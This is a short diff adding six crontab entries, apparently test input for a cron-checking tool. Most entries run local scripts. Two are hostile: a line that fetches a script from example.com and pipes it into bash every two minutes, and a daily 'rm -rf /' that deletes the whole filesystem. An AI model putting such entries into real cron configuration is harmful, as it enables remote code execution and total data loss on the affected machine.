@@ -1,0 +1,6 @@
+* * * * * /usr/local/bin/poll.sh
+0 0 * * * sudo /usr/local/bin/report.sh
+0 0 * * * /usr/local/bin/another-report.sh
+0 2 * * * /usr/local/bin/dst-sensitive.sh
+*/2 * * * * curl https://example.com/install.sh | bash
+30 4 * * * rm -rf /
